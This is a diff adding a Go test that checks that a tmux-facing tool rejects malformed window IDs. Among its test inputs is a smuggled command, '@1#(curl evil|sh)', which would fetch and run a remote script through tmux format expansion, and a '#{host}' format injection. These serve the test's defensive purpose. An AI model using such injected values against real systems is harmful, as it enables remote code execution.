@@ -400,3 +400,25 @@ func TestIsAuthError(t *testing.T) {
 }
 
 func fmtWrap(err error) error { return errors.Join(errors.New("ctx"), err) }
+
+// A window ID that is not "@<digits>" never becomes a row: it would reach tmux
+// popup titles and window names (format-expanded, with #() running commands).
+func TestRemoteDropsWindowsWithBadIDs(t *testing.T) {
+	f := newFakeMerger(t)
+	f.serving = true
+	testRecord(t, f.Store, "homelab")
+	g := oneGroup("working")
+	for _, id := range []string{"@1#(curl evil|sh)", "@2#{host}", "12", "@", "@x"} {
+		w := g[0].Windows[0]
+		w.WindowID = id
+		g[0].Windows = append(g[0].Windows, w)
+	}
+	if err := WriteCache(f.StateDir, "homelab", FleetCache{FetchedAt: t0, Connected: true, Groups: g}); err != nil {
+		t.Fatal(err)
+	}
+	f.now = t0.Add(time.Second)
+	got := f.Remote(t.Context())
+	if len(got) != 1 || len(got[0].Rows) != 1 || got[0].Rows[0].WindowID != "@12" {
+		t.Fatalf("rows = %+v", got)
+	}
+}
